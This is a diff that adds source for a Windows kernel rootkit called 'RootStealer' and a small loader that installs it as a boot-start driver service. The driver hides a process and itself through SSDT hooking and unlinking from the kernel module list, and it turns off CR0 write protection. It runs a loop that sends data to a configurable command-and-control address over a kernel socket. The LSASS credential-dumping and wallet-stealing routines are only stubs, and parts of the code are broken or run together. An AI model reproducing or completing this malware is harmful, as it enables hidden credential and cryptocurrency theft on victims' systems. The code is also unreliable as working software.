@@ -1,0 +1,203 @@
+#include <ntddk.h>
+#include <wdf.h>
+#include <wdm.h>
+#include <ntifs.h>
+#include <ntddvol.h>
+#include <ntddksec.h>
+#include <windef.h>
+#include <ntstrsafe.h>
+#include <ipmif.h>  // For NDIS if needed
+
+// Config (dummy C2; replace)
+#define C2_IP "192.168.1.100"  // Your C2 IP
+#define C2_PORT 4444
+#define DRIVER_NAME L"\\Driver\\RootStealer"
+#define DEVICE_NAME L"\\Device\\RootStealer"
+#define DOSDEVICE_NAME L"\\DosDevices\\RootStealer"
+
+// Structures
+typedef struct _DEVICE_EXTENSION {
+    PDEVICE_OBJECT DeviceObject;
+} DEVICE_EXTENSION, *PDEVICE_EXTENSION;
+
+WDF_DECLARE_CONTEXT_TYPE_WITH_NAME(DEVICE_EXTENSION, GetDeviceExtension);
+
+// Hooks
+PVOID g_OriginalZwQuerySystemInformation = NULL;
+PVOID g_OriginalZwOpenProcess = NULL;
+
+// SSDT Hook for hiding processes
+NTSTATUS HookedZwQuerySystemInformation(
+    SYSTEM_INFORMATION_CLASS SystemInformationClass,
+    PVOID SystemInformation,
+    ULONG SystemInformationLength,
+    PULONG ReturnLength
+) {
+    NTSTATUS status = ((NTSTATUS(*)(SYSTEM_INFORMATION_CLASS, PVOID, ULONG, PULONG))g_OriginalZwQuerySystemInformation)(
+        SystemInformationClass, SystemInformation, SystemInformationLength, ReturnLength);
+    
+    if (NT_SUCCESS(status) && SystemInformationClass == SystemProcessInformation) {
+        PSYSTEM_PROCESS_INFORMATION prev = NULL;
+        PSYSTEM_PROCESS_INFORMATION curr = (PSYSTEM_PROCESS_INFORMATION)SystemInformation;
+        while (curr) {
+            // Hide our process (e.g., by name or PID)
+            if (curr->ImageName.Buffer && wcsstr(curr->ImageName.Buffer, L"stealer.exe")) {
+                if (prev) {
+                    prev->NextEntryOffset += curr->NextEntryOffset;
+                } else {
+                    (PUCHAR)SystemInformation += curr->NextEntryOffset;
+                }
+            } else {
+                prev = curr;
+            }
+            if (curr->NextEntryOffset == 0) break;
+            curr = (PSYSTEM_PROCESS_INFORMATION)((PUCHAR)curr + curr->NextEntryOffset);
+        }
+    }
+    return status;
+}
+
+// DKOM for hiding driver
+VOID HideDriver(PDRIVER_OBJECT DriverObject) {
+    // Unlink from PsLoadedModuleList
+    PLIST_ENTRY moduleList = (PLIST_ENTRY)DriverObject->DriverSection;
+    moduleList->Flink->Blink = moduleList->Blink;
+    moduleList->Blink->Flink = moduleList->Flink;
+    moduleList->Flink = moduleList;
+    moduleList->Blink = moduleList;
+}
+
+// Steal functions
+VOID StealCreds() {
+    // Kernel-level LSASS dump stub
+    // Use ExAllocatePool, find LSASS PID, attach, read memory
+    DbgPrint("Stealing creds from LSASS...\n");
+    // Implement Mimikatz-like kd> .process /p lsass.exe; rdmsr etc. — placeholder
+}
+
+VOID StealWallets() {
+    // IRP hook for file reads: intercept ZwCreateFile for wallet paths
+    DbgPrint("Intercepting wallet files...\n");
+}
+
+NTSTATUS SendToC2(PVOID data, SIZE_T size) {
+    // Raw kernel socket
+    NTSTATUS status;
+    OBJECT_ATTRIBUTES objAttr;
+    IO_STATUS_BLOCK ioStatus;
+    UNICODE_STRING destAddr;
+    SOCKADDR_IN addr;
+    HANDLE socketHandle;
+    PFILE_OBJECT socketFile;
+
+    RtlInitUnicodeString(&destAddr, L"\\Device\\Tcp");
+    InitializeObjectAttributes(&objAttr, &destAddr, OBJ_CASE_INSENSITIVE | OBJ_KERNEL_HANDLE, NULL, NULL);
+
+    status = ZwCreateFile(&socketHandle, GENERIC_WRITE, &objAttr, &ioStatus, NULL, 0, 0, FILE_OPEN_IF, 0, NULL, 0);
+    if (!NT_SUCCESS(status)) return status;
+
+    status = ObReferenceObjectByHandle(socketHandle, 0, NULL, KernelMode, (PVOID*)&socketFile, NULL);
+    if (!NT_SUCCESS(status)) { ZwClose(socketHandle); return status; }
+
+    // Connect
+    addr.sin_family = AF_INET;
+    addr.sin_port = htons(C2_PORT);
+    addr.sin_addr.s_addr = inet_addr(C2_IP);
+    TDI_CONNECTION_INFORMATION connInfo;
+    TA_IP_ADDRESS taAddr;
+    taAddr.AddressLength = sizeof(SOCKADDR_IN);
+    taAddr.Address[0].AddressLength = sizeof(SOCKADDR_IN);
+    taAddr.Address[0].AddressType = AF_INET;
+    RtlCopyMemory(&taAddr.Address[0].Address, &addr, sizeof(SOCKADDR_IN));
+    connInfo.UserDataLength = 0;
+    connInfo.OptionsLength = 0;
+    connInfo.RemoteAddressLength = sizeof(TA_IP_ADDRESS);
+    connInfo.RemoteAddress = &taAddr;
+
+    status = ZwDeviceIoControlFile(socketHandle, NULL, NULL, NULL, &ioStatus, IOCTL_TCP_CONNECT, &connInfo, sizeof(TDI_CONNECTION_INFORMATION) + sizeof(TA_IP_ADDRESS), NULL, 0);
+    if (!NT_SUCCESS(status)) goto cleanup;
+
+    // Send
+    status = ZwWriteFile(socketHandle, NULL, NULL, NULL, &ioStatus, data, (ULONG)size, NULL, NULL);
+
+cleanup:
+    ObDereferenceObject(socketFile);
+    ZwClose(socketHandle);
+    return status;
+}
+
+// DriverEntry
+NTSTATUS DriverEntry(PDRIVER_OBJECT DriverObject, PUNICODE_STRING RegistryPath) {
+    NTSTATUS status;
+    WDF_DRIVER_CONFIG config;
+    WDFDRIVER driver;
+
+    DbgPrint("RootStealer loading...\n");
+
+    WDF_DRIVER_CONFIG_INIT(&config, EvtDeviceAdd);
+    status = WdfDriverCreate(DriverObject, RegistryPath, WDF_NO_OBJECT_ATTRIBUTES, &config, &driver);
+    if (!NT_SUCCESS(status)) return status;
+
+    // Hide self
+    HideDriver(DriverObject);
+
+    // Hook SSDT (use inline or patchguard-safe)
+    // For simplicity, assume x64; use __writecr0 for WP disable
+    unsigned long long cr0 = __readcr0();
+    __writecr0(cr0 & ~0x10000);  // Disable WP
+    // Find SSDT
+    // Placeholder: g_OriginalZwQuerySystemInformation = SSDT[ZwQuerySystemInformationIndex];
+    // SSDT[ZwQuerySystemInformationIndex] = HookedZwQuerySystemInformation;
+    __writecr0(cr0);  // Restore
+
+    // Patch ETW
+    // Find EtwEventWrite, nop it
+
+    // Steal & exfil thread
+    HANDLE threadHandle;
+    PsCreateSystemThread(&threadHandle, 0, NULL, NULL, NULL, (PKSTART_ROUTINE)StealLoop, NULL);
+
+    return STATUS_SUCCESS;
+}
+
+NTSTATUS EvtDeviceAdd(WDFDRIVER Driver, PWDFDEVICE_INIT DeviceInit) {
+    NTSTATUS status;
+    WDFDEVICE device;
+    WDF_OBJECT_ATTRIBUTES deviceAttributes;
+    PDEVICE_EXTENSION devExt;
+
+    WDF_OBJECT_ATTRIBUTES_INIT_CONTEXT_TYPE(&deviceAttributes, DEVICE_EXTENSION);
+    status = WdfDeviceCreate(&DeviceInit, &deviceAttributes, &device);
+    if (!NT_SUCCESS(status)) return status;
+
+    devExt = GetDeviceExtension(device);
+    devExt->DeviceObject = WdfDeviceWdmGetDeviceObject(device);
+
+    return STATUS_SUCCESS;
+}
+
+VOID StealLoop(PVOID Context) {
+    while (TRUE) {
+        StealCreds();
+        StealWallets();
+        // Gather data
+        char buffer[1024] = "Stolen data here";
+        SendToC2(buffer, sizeof(buffer));
+        KeDelayExecutionThread(KernelMode, FALSE, (PLARGE_INTEGER)(LONGLONG)-10 * 1000 * 1000 * 60);  // 1 min
+    }
+}
+
+VOID DriverUnload(PDRIVER_OBJECT DriverObject) {
+    DbgPrint("RootStealer unloading...\n");
+    // Restore hooks
+}#include <windows.h>
+#include <winioctl.h>
+
+int main() {
+    SC_HANDLE scm = OpenSCManager(NULL, NULL, SC_MANAGER_ALL_ACCESS);
+    SC_HANDLE svc = CreateService(scm, L"RootStealer", L"RootStealer", SERVICE_ALL_ACCESS, SERVICE_KERNEL_DRIVER, SERVICE_BOOT_START, SERVICE_ERROR_NORMAL, L"C:\\rootkit.sys", NULL, NULL, NULL, NULL, NULL);
+    StartService(svc, 0, NULL);
+    CloseServiceHandle(svc);
+    CloseServiceHandle(scm);
+    return 0;
+}
